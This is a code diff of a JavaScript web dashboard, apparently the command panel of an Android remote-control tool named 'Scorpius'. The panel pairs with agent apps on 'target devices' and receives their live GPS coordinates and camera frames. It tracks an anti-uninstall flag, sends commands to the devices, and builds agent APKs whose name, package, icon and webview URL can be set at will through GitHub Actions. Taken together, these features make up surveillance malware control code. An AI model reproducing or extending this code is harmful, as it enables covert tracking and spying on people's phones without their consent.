+      line("  workflow: " + ghWf, "dim");
+
       try {
-        await loadSupabaseSdk();
-        supaClient = window.supabase.createClient(supaUrl, supaAnon, {
-          realtime: { params: { eventsPerSecond: 40 } }
-        });
-        subscribeChannel();
-        connected = true;
-        window.ScorpiusBridge = { send, pairingKey, displayPairingKey, isConnected: () => connected, liveDevices };
-      } catch (e) {
-        console.error("[Scorpius] Boot error:", e);
-      }
-    }
-
-    function subscribeChannel() {
-      const topic = "scorpius:" + pairingKey;
-      channel = supaClient.channel(topic, {
-        config: { broadcast: { self: false, ack: true }, presence: { key: "dashboard" } }
-      });
-
-      channel.on("broadcast", { event: "device:hello" }, (p) => onDeviceHello(p.payload));
-      channel.on("broadcast", { event: "device:heartbeat" }, (p) => onDeviceHeartbeat(p.payload));
-      channel.on("broadcast", { event: "device:ack" }, (p) => onDeviceAck(p.payload));
-      channel.on("broadcast", { event: "device:bye" }, (p) => onDeviceBye(p.payload));
-      channel.on("broadcast", { event: "location:sample" }, (p) => onLocationSample(p.payload));
-      channel.on("broadcast", { event: "camera:frame" }, (p) => onCameraFrame(p.payload));
-
-      channel.on("presence", { event: "sync" }, () => {
-        const state = channel.presenceState();
-        const agents = new Set();
-        Object.keys(state).forEach((key) => {
-          state[key].forEach((entry) => {
-            if (entry.role === "agent" && entry.device_id) agents.add(entry.device_id);
-          });
-        });
-        liveDevices.forEach((d, id) => { d.online = agents.has(id); });
-        syncToUI();
-      });
-
-      channel.subscribe(async (status) => {
-        if (status === "SUBSCRIBED") {
-          console.log("[Scorpius] Channel subscribed:", topic);
-          await channel.track({ role: "dashboard", joined_at: new Date().toISOString() });
-        }
-      });
-    }
-
-    function onDeviceHello(p) {
-      if (!p || !p.device_id) return;
-      const d = {
-        id: p.device_id, name: p.name || p.model || "Unknown",
-        model: (p.model || "") + " · Android " + (p.android_version || "?"),
-        android: p.android_version || "?", ip: p.ip || "-",
-        battery: p.battery || 0, seen: "Baru saja", online: true,
-        antiUninstall: !!p.anti_uninstall, agent_version: p.agent_version || "-",
-        last_seen: Date.now()
-      };
-      liveDevices.set(p.device_id, d);
-      syncToUI();
-      if (typeof toast === "function") toast("Device terhubung: " + d.name);
-    }
-    function onDeviceHeartbeat(p) {
-      if (!p || !p.device_id) return;
-      const d = liveDevices.get(p.device_id);
-      if (!d) return;
-      d.battery = p.battery ?? d.battery;
-      d.ip = p.ip || d.ip;
-      d.seen = "Baru saja";
-      d.last_seen = Date.now();
-      d.online = true;
-      syncToUI();
-    }
-    function onDeviceBye(p) {
-      if (!p || !p.device_id) return;
-      const d = liveDevices.get(p.device_id);
-      if (!d) return;
-      d.online = false; d.seen = "Keluar";
-      syncToUI();
-    }
-    function onDeviceAck(p) {
-      if (!p || !p.cmd_id) return;
-      const cb = commandAcks.get(p.cmd_id);
-      if (cb) { cb(p); commandAcks.delete(p.cmd_id); }
-      if (typeof toast === "function") toast("Ack: " + p.cmd + " → " + p.status);
-    }
-    function onLocationSample(p) {
-      if (!p || !p.lat || !p.lng) return;
-      const elCoord = document.getElementById("gps-coord-text");
-      const elAcc = document.getElementById("gps-acc-text");
-      if (elCoord) elCoord.textContent = p.lat.toFixed(6) + ", " + p.lng.toFixed(6);
-      if (elAcc) elAcc.textContent = "±" + (p.accuracy ? p.accuracy.toFixed(0) : "?") + " m · " + (p.provider || "gps");
-    }
-    function onCameraFrame(p) {
-      if (!p || !p.jpg_base64) return;
-      const screen = document.getElementById("live-full-screen");
-      if (!screen) return;
-      screen.innerHTML = `<img src="data:image/jpeg;base64,${p.jpg_base64}" style="width:100%;height:100%;object-fit:contain;border-radius:10px;">`;
-    }
-
-    function send(cmd, deviceId, payload) {
-      if (!channel) {
-        if (typeof toast === "function") toast("Belum terhubung ke Supabase", true);
-        return Promise.reject("not connected");
-      }
-      const cmdId = (crypto && crypto.randomUUID) ? crypto.randomUUID() : (Date.now() + "_" + Math.random().toString(36).slice(2));
-      return new Promise((resolve) => {
-        commandAcks.set(cmdId, resolve);
-        channel.send({
-          type: "broadcast", event: "command:dispatch",
-          payload: { cmd_id: cmdId, cmd, device_id: deviceId, payload: payload || {} }
-        });
-        setTimeout(() => {
-          if (commandAcks.has(cmdId)) {
-            commandAcks.delete(cmdId);
-            resolve({ status: "timeout" });
+        const dispatchResp = await fetch(
+          `https://api.github.com/repos/${ghRepo}/actions/workflows/${encodeURIComponent(ghWf)}/dispatches`,
+          {
+            method: "POST",
+            headers: {
+              "Authorization": "Bearer " + ghToken,
+              "Accept": "application/vnd.github+json",
+              "Content-Type": "application/json"
+            },
+            body: JSON.stringify({
+              ref: "main",
+              inputs: {
+                app_name: name,
+                package_name: pkg,
+                webview_url: url,
+                version_name: ver,
+                version_code: vcode,
+                icon_base64: iconDataUrl || "",
+                extra_file_name: uploadedFile ? uploadedFile.name : ""
+              }
+            })
           }
-        }, 8000);
-      });
-    }
+        );
 
-    function syncToUI() {
-      if (typeof devices !== "undefined" && Array.isArray(devices)) {
-        const arr = Array.from(liveDevices.values());
-        devices.length = 0;
-        arr.forEach(d => devices.push(d));
-        if (typeof renderList === "function") renderList();
+        if (!dispatchResp.ok) {
+          const errTxt = await dispatchResp.text();
+          throw new Error("HTTP " + dispatchResp.status + " " + errTxt.slice(0, 200));
+        }
+        line("  ✓ workflow dispatched", "ok");
+        line("  menunggu run baru muncul...", "dim");
+
+        let run = null;
+        for (let i = 0; i < 30; i++) {
+          await new Promise(r => setTimeout(r, 2000));
+          const runsResp = await fetch(
+            `https://api.github.com/repos/${ghRepo}/actions/runs?event=workflow_dispatch&per_page=10`,
+            { headers: { "Authorization": "Bearer " + ghToken, "Accept": "application/vnd.github+json" } }
+          );
+          if (!runsResp.ok) continue;
+          const runsData = await runsResp.json();
+          const list = runsData.workflow_runs || [];
+          run = list.find(r => r.path && r.path.endsWith(ghWf));
+          if (run && (Date.now() - new Date(run.created_at).getTime()) < 60000) break;
+        }
+        if (!run) throw new Error("Run tidak muncul dalam 60 detik");
+
+        line("  run #" + run.run_number + " · " + run.html_url, "dim");
+        line("  status: " + run.status + " · " + (run.conclusion || "-"), "dim");
+
+        let finalRun = run;
+        for (let i = 0; i < 180; i++) {
+          await new Promise(r => setTimeout(r, 3000));
+          const rResp = await fetch(
+            `https://api.github.com/repos/${ghRepo}/actions/runs/${run.id}`,
+            { headers: { "Authorization": "Bearer " + ghToken, "Accept": "application/vnd.github+json" } }
+          );
+          if (!rResp.ok) continue;
+          finalRun = await rResp.json();
+          if (finalRun.status === "completed") break;
+          if (i % 5 === 0) line("  ... masih berjalan (" + (finalRun.status || "queued") + ")", "dim");
+        }
+
+        if (finalRun.conclusion !== "success") {
+          throw new Error("Build gagal: " + finalRun.conclusion);
+        }
+        line("BUILD SUCCESSFUL", "ok");
+
+        const artResp = await fetch(
+          `https://api.github.com/repos/${ghRepo}/actions/runs/${finalRun.id}/artifacts`,
+          { headers: { "Authorization": "Bearer " + ghToken, "Accept": "application/vnd.github+json" } }
+        );
+        const artData = await artResp.json();
+        const art = (artData.artifacts || [])[0];
+        if (!art) throw new Error("Tidak ada artifact");
+
+        line("  artifact: " + art.name + " (" + (art.size_in_bytes / 1024 / 1024).toFixed(2) + " MB)", "dim");
+
+        window.__lastArtifact = {
+          name: art.name,
+          size: (art.size_in_bytes / 1024 / 1024).toFixed(2) + " MB",
+          download_url: art.archive_download_url,
+          run_url: finalRun.html_url,
+          repo: ghRepo,
+          token: ghToken
+        };
+
+        document.getElementById("res-name").textContent = name + " (" + ver + ")";
+        document.getElementById("res-pkg").textContent = pkg;
+        document.getElementById("res-ver").textContent = ver + " / " + vcode;
+        document.getElementById("res-size").textContent = window.__lastArtifact.size;
+        document.getElementById("res-icon").textContent = iconDataUrl ? "kustom" : "default";
+        resultCard.classList.remove("hidden");
+
+        termStatus.className = "t-status done";
+        termStatusText.textContent = "done";
+        toast("Build selesai — APK siap diunduh");
+        setTimeout(() => resultCard.scrollIntoView({ behavior: "smooth", block: "center" }), 120);
+      } catch (err) {
+        line("ERROR: " + err.message, "err");
+        termStatus.className = "t-status error";
+        termStatusText.textContent = "error";
+        toast("Build gagal: " + err.message, true);
+      } finally {
+        clone.disabled = false;
       }
-    }
+    });
+  }
 
-    function installSettingsUI() {
-      const origRender = window.renderDrawerContent;
-      window.renderDrawerContent = function() {
-        if (typeof origRender === "function") origRender();
-        const drawerMenu = document.getElementById("drawer-menu");
-        if (!drawerMenu || document.getElementById("scorpius-settings-item")) return;
-        const item = document.createElement("div");
-        item.id = "scorpius-settings-item";
-        item.className = "drawer-item";
-        item.innerHTML = `
-          <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-            <circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 1 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 1 1-4 0v-.09a1.65 1.65 0 0 0-1-1.51 1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 1 1-2.83-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 1 1 0-4h.09a1.65 1.65 0 0 0 1.51-1 1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 1 1 2.83-2.83l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 1 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 1 1 2.83 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 1 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z"/>
-          </svg>
-          Backend & Pairing
-        `;
-        item.addEventListener("click", openSettingsModal);
-        drawerMenu.appendChild(item);
-      };
-    }
+  function installDownloadHook() {
+    const btn = document.getElementById("res-download-btn");
+    if (!btn || btn.__scorpiusHooked) return;
+    const clone = btn.cloneNode(true);
+    btn.parentNode.replaceChild(clone, btn);
+    clone.__scorpiusHooked = true;
+    clone.addEventListener("click", async () => {
+      const art = window.__lastArtifact;
+      if (!art) { toast("Belum ada artifact", true); return; }
+      try {
+        const resp = await fetch(art.download_url, {
+          headers: { "Authorization": "Bearer " + art.token, "Accept": "application/vnd.github+json" }
+        });
+        if (!resp.ok) throw new Error("HTTP " + resp.status);
+        const blob = await resp.blob();
+        const a = document.createElement("a");
+        a.href = URL.createObjectURL(blob);
+        a.download = art.name + ".zip";
+        document.body.appendChild(a);
+        a.click();
+        setTimeout(() => { URL.revokeObjectURL(a.href); a.remove(); }, 1000);
+        toast("ZIP artifact diunduh — ekstrak untuk dapat APK");
+      } catch (e) {
+        toast("Gagal unduh: " + e.message, true);
+        window.open(art.run_url, "_blank");
+      }
+    });
+  }
 
-    function openSettingsModal() {
-      const body = `
+  function installShareHook() {
+    const btn = document.getElementById("res-share-btn");
+    if (!btn || btn.__scorpiusHooked) return;
+    const clone = btn.cloneNode(true);
+    btn.parentNode.replaceChild(clone, btn);
+    clone.__scorpiusHooked = true;
+    clone.addEventListener("click", () => {
+      const art = window.__lastArtifact;
+      const modalContent = document.getElementById("modal-content");
+      const modalOverlay = document.getElementById("modal-overlay");
+      const name = document.getElementById("res-name").textContent;
+      const pkg = document.getElementById("res-pkg").textContent;
+      modalContent.innerHTML = `
         <div class="modal-head">
-          <div class="mh-title">Backend & Pairing</div>
+          <div class="mh-title">Bagikan APK</div>
           <button class="mh-close" id="modal-close-btn" aria-label="Tutup">
             <svg viewBox="0 0 24 24"><line x1="6" y1="6" x2="18" y2="18"/><line x1="18" y1="6" x2="6" y2="18"/></svg>
           </button>
         </div>
         <div class="modal-body">
-          <div class="sf-field">
-            <label class="sf-label">Pairing Key <span class="opt">otomatis — copy ke agent</span></label>
-            <div style="display:flex;gap:6px;align-items:center;">
-              <input type="text" id="sb-pairing" class="sf-input mono" readonly value="${displayPairingKey()}" style="flex:1;font-size:14px;letter-spacing:1px;">
-              <button type="button" id="sb-copy-pairing" class="small-btn" style="flex:0 0 auto;">COPY</button>
-            </div>
-            <div class="sf-hint">Paste key ini di APK agent saat pertama kali dibuka.</div>
-          </div>
-          <div class="sf-field">
-            <label class="sf-label">Supabase URL</label>
-            <input type="url" id="sb-url" class="sf-input mono" placeholder="https://xxxxx.supabase.co" value="${supaUrl}" autocomplete="off">
-          </div>
-          <div class="sf-field">
-            <label class="sf-label">Supabase Anon Key</label>
-            <textarea id="sb-anon" class="sf-textarea mono" style="min-height:56px;font-size:11px;" placeholder="eyJhbGci..." autocomplete="off">${supaAnon}</textarea>
-          </div>
-          <div class="sf-field">
-            <label class="sf-label">Status Koneksi</label>
-            <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:#166534;">${connected ? "TERHUBUNG" : "BELUM TERHUBUNG"}</div>
-          </div>
-        </div>
-        <div class="modal-foot">
-          <button class="mf-btn cancel" id="sb-cancel">Batal</button>
-          <button class="mf-btn primary" id="sb-save">Simpan & Reconnect</button>
+          <p class="sheet-sub">${name} · ${pkg}</p>
+          ${art ? `<div class="sf-hint" style="margin-bottom:10px;">Artifact: <strong>${art.name}</strong> · ${art.size}</div>` : ""}
+          <div class="sf-hint" style="margin-bottom:10px;">APK harus diunduh via GitHub (perlu login). Link release tersedia di tombol "Buka Run GitHub".</div>
+          <button class="mf-btn primary" style="width:100%;margin-bottom:8px;" id="open-run-btn">Buka Run GitHub</button>
+          <button class="mf-btn cancel" style="width:100%;" id="open-picker-btn">Kirim ke Device Target</button>
         </div>
       `;
-      if (typeof openModal === "function") openModal(body);
-      setTimeout(() => {
-        const close = () => { if (typeof closeModal === "function") closeModal(); };
-        const mc = document.getElementById("modal-close-btn");
-        if (mc) mc.addEventListener("click", close);
-        const sbCancel = document.getElementById("sb-cancel");
-        if (sbCancel) sbCancel.addEventListener("click", close);
-        const sbCopy = document.getElementById("sb-copy-pairing");
-        if (sbCopy) sbCopy.addEventListener("click", () => {
-          const inp = document.getElementById("sb-pairing");
-          inp.select();
-          try { document.execCommand("copy"); } catch(e) {}
-          if (navigator.clipboard) navigator.clipboard.writeText(pairingKey).catch(() => {});
-          if (typeof toast === "function") toast("Pairing key disalin");
-        });
-        const sbSave = document.getElementById("sb-save");
-        if (sbSave) sbSave.addEventListener("click", () => {
-          const u = document.getElementById("sb-url").value.trim();
-          const a = document.getElementById("sb-anon").value.trim();
-          if (!u || !a) { if (typeof toast === "function") toast("URL + anon key wajib diisi", true); return; }
-          localStorage.setItem(CONFIG_KEY_URL, u);
-          localStorage.setItem(CONFIG_KEY_ANON, a);
-          localStorage.setItem(CONFIG_KEY_PAIR, pairingKey);
-          if (typeof toast === "function") toast("Tersimpan, memuat ulang...");
-          setTimeout(() => location.reload(), 600);
-        });
-      }, 30);
-    }
-
-    function installCommandHook() {
-      if (typeof window.handleFeatureTap !== "function") {
-        setTimeout(installCommandHook, 300);
-        return;
-      }
-      if (window.__scorpiusHookInstalled) return;
-      window.__scorpiusHookInstalled = true;
-      const original = window.handleFeatureTap;
-      window.handleFeatureTap = function (fid) {
-        original.apply(this, arguments);
-        if (!connected) return;
-        const d = window.currentDevice;
-        if (!d || !d.id) return;
-        const state = (typeof getFeatureState === "function" && getFeatureState(d.id, fid)) || false;
-        const params = (typeof getFeatureParams === "function" && getFeatureParams(d.id, fid)) || {};
-        const payload = { state, ...params };
-        send(fid, d.id, payload).then(ack => {
-          if (ack && ack.status === "ok") {
-            if (typeof toast === "function") toast(fid + " → ok");
-          }
-        }).catch(() => {});
-      };
-    }
-
-    if (document.readyState === "loading") {
-      document.addEventListener("DOMContentLoaded", () => {
-        boot();
-        setTimeout(installCommandHook, 800);
+      modalOverlay.classList.add("open");
+      document.body.classList.add("modal-open");
+      document.getElementById("modal-close-btn").addEventListener("click", () => {
+        modalOverlay.classList.remove("open"); document.body.classList.remove("modal-open");
       });
-    } else {
-      boot();
-      setTimeout(installCommandHook, 800);
+      document.getElementById("open-run-btn").addEventListener("click", () => {
+        if (art && art.run_url) window.open(art.run_url, "_blank");
+      });
+      document.getElementById("open-picker-btn").addEventListener("click", () => {
+        modalContent.innerHTML = `
+          <div class="modal-head">
+            <div class="mh-title">Pilih Device Target</div>
+            <button class="mh-close" id="modal-close-btn" aria-label="Tutup">
+              <svg viewBox="0 0 24 24"><line x1="6" y1="6" x2="18" y2="18"/><line x1="18" y1="6" x2="6" y2="18"/></svg>
+            </button>
+          </div>
+          <div class="modal-body">
+            ${window.devices && window.devices.length === 0 ? '<div class="sf-hint">Belum ada device terhubung.</div>'
+              : (window.devices || []).map((d) => `
+                <div class="pick-device" data-device="${d.id}">
+                  <div class="p-ic"><svg viewBox="0 0 24 24"><rect x="6" y="2" width="12" height="20" rx="2.5"/><line x1="10" y1="6" x2="14" y2="6"/><line x1="11" y1="18" x2="13" y2="18"/></svg></div>
+                  <div class="p-txt"><div class="p-name">${d.name}</div><div class="p-meta">${d.model}</div></div>
+                  <span class="p-tag ${d.online ? "on" : "off"}">${d.online ? "ONLINE" : "OFFLINE"}</span>
+                </div>`).join("")}
+          </div>
+        `;
+        document.getElementById("modal-close-btn").addEventListener("click", () => {
+          modalOverlay.classList.remove("open"); document.body.classList.remove("modal-open");
+        });
+        modalContent.querySelectorAll(".pick-device").forEach(el => {
+          el.addEventListener("click", () => {
+            const devId = el.dataset.device;
+            const dev = (window.devices || []).find(x => String(x.id) === String(devId));
+            if (!dev) return;
+            if (!dev.online) { toast(dev.name + " offline", true); return; }
+            if (art) {
+              sendCommand("open_url", dev.id, { url: art.run_url }).catch(() => {});
+              toast("Perintah kirim link ke " + dev.name + " dikirim");
+            }
+            modalOverlay.classList.remove("open");
+            document.body.classList.remove("modal-open");
+          });
+        });
+      });
+    });
+  }
+
+  function openBackendModal(opts) {
+    opts = opts || {};
+    const modalContent = document.getElementById("modal-content");
+    const modalOverlay = document.getElementById("modal-overlay");
+    modalContent.innerHTML = `
+      <div class="modal-head">
+        <div class="mh-title">Backend & Pairing</div>
+        <button class="mh-close" id="modal-close-btn" aria-label="Tutup">
+          <svg viewBox="0 0 24 24"><line x1="6" y1="6" x2="18" y2="18"/><line x1="18" y1="6" x2="6" y2="18"/></svg>
+        </button>
+      </div>
+      <div class="modal-body">
+        <div class="sf-field">
+          <label class="sf-label">Pairing Key <span class="opt">copy ke agent</span></label>
+          <div style="display:flex;gap:6px;align-items:center;">
+            <input type="text" id="sb-pairing" class="sf-input mono" readonly value="${fmtPairing()}" style="flex:1;font-size:14px;letter-spacing:1px;">
+            <button type="button" id="sb-copy-pairing" class="small-btn" style="flex:0 0 auto;">COPY</button>
+          </div>
+          <div class="sf-hint">Paste key ini di APK agent saat pertama kali dibuka.</div>
+        </div>
+        <div class="sf-field">
+          <label class="sf-label">Supabase URL</label>
+          <input type="url" id="sb-url" class="sf-input mono" placeholder="https://xxxxx.supabase.co" value="${sbUrl}" autocomplete="off">
+        </div>
+        <div class="sf-field">
+          <label class="sf-label">Supabase Anon Key</label>
+          <textarea id="sb-anon" class="sf-textarea mono" style="min-height:56px;font-size:11px;" placeholder="eyJhbGci..." autocomplete="off">${sbAnon}</textarea>
+        </div>
+        <div class="sf-field">
+          <label class="sf-label">Status Koneksi</label>
+          <div id="sb-conn-status" style="font-family:'JetBrains Mono',monospace;font-size:11px;">${connectionState}</div>
+        </div>
+
+        <div style="height:1px;background:rgba(0,0,0,.15);margin:14px 0;"></div>
+        <div class="sf-label" style="font-size:13px;margin-bottom:8px;">GitHub Actions · Build APK</div>
+
+        <div class="sf-field">
+          <label class="sf-label">Repo Build <span class="opt">owner/repo</span></label>
+          <input type="text" id="gh-repo" class="sf-input mono" placeholder="username/scorpius-agent" value="${ghRepo}" autocomplete="off">
+        </div>
+        <div class="sf-field">
+          <label class="sf-label">Workflow File <span class="opt">file .yml di .github/workflows/</span></label>
+          <input type="text" id="gh-wf" class="sf-input mono" placeholder="build-apk.yml" value="${ghWf}" autocomplete="off">
+        </div>
+        <div class="sf-field">
+          <label class="sf-label">GitHub Token <span class="opt">classic, scope: repo + workflow</span></label>
+          <textarea id="gh-token" class="sf-textarea mono" style="min-height:56px;font-size:11px;" placeholder="ghp_..." autocomplete="off">${ghToken}</textarea>
+          <div class="sf-hint">Buat di github.com → Settings → Developer settings → Tokens (classic) → centang <code>repo</code> + <code>workflow</code>.</div>
+        </div>
+      </div>
+      <div class="modal-foot">
+        <button class="mf-btn cancel" id="sb-cancel">Batal</button>
+        <button class="mf-btn primary" id="sb-save">Simpan & Reconnect</button>
+      </div>
+    `;
+    modalOverlay.classList.add("open");
+    document.body.classList.add("modal-open");
+    const close = () => { modalOverlay.classList.remove("open"); document.body.classList.remove("modal-open"); };
+    document.getElementById("modal-close-btn").addEventListener("click", close);
+    document.getElementById("sb-cancel").addEventListener("click", close);
+    document.getElementById("sb-copy-pairing").addEventListener("click", () => {
+      const inp = document.getElementById("sb-pairing");
+      inp.select();
+      try { document.execCommand("copy"); } catch(e) {}
+      if (navigator.clipboard) navigator.clipboard.writeText(pairing).catch(() => {});
+      toast("Pairing key disalin");
+    });
+    document.getElementById("sb-save").addEventListener("click", () => {
+      const u = document.getElementById("sb-url").value.trim();
+      const a = document.getElementById("sb-anon").value.trim();
+      const r = document.getElementById("gh-repo").value.trim();
+      const w = document.getElementById("gh-wf").value.trim() || "build-apk.yml";
+      const t = document.getElementById("gh-token").value.trim();
+      if (u && a) {
+        localStorage.setItem(LS_SB_URL, u);
+        localStorage.setItem(LS_SB_ANON, a);
+      }
+      if (r) localStorage.setItem(LS_GH_REPO, r);
+      if (w) localStorage.setItem(LS_GH_WF, w);
+      if (t) localStorage.setItem(LS_GH_TOKEN, t);
+      localStorage.setItem(LS_PAIRING, pairing);
+      toast("Tersimpan — memuat ulang...");
+      setTimeout(() => location.reload(), 500);
+    });
+    if (opts.focusGithub) {
+      const el = document.getElementById("gh-repo");
+      if (el) setTimeout(() => el.focus(), 100);
     }
-  })();
+  }
+
+  function updateStatusUI() {
+    const el = document.getElementById("sb-conn-status");
+    if (el) el.textContent = connectionState;
+  }
+
+  function initHooks() {
+    const setupOnce = () => {
+      if (!installFeatureHook()) return false;
+      installLiveHook();
+      installLiveStopHook();
+      installAntiUninstallHook();
+      installChatHook();
+      installRefreshHook();
+      installBuildHook();
+      installDownloadHook();
+      installShareHook();
+      return true;
+    };
+
+    if (!setupOnce()) {
+      let attempts = 0;
+      const intv = setInterval(() => {
+        attempts++;
+        if (setupOnce() || attempts > 20) clearInterval(intv);
+      }, 300);
+    }
+  }
+
+  function boot() {
+    connectSupabase();
+    initHooks();
+  }
+
+  if (document.readyState === "loading") {
+    document.addEventListener("DOMContentLoaded", () => setTimeout(boot, 200));
+  } else {
+    setTimeout(boot, 200);
+  }
+
+  window.Scorpius = {
+    get pairing() { return pairing; },
+    get connected() { return connected; },
+    get connectionState() { return connectionState; },
+    send: sendCommand,
+    openBackendModal,
+    reconnect: connectSupabase
+  };
+})();
 </script>
 </body>
 </html>
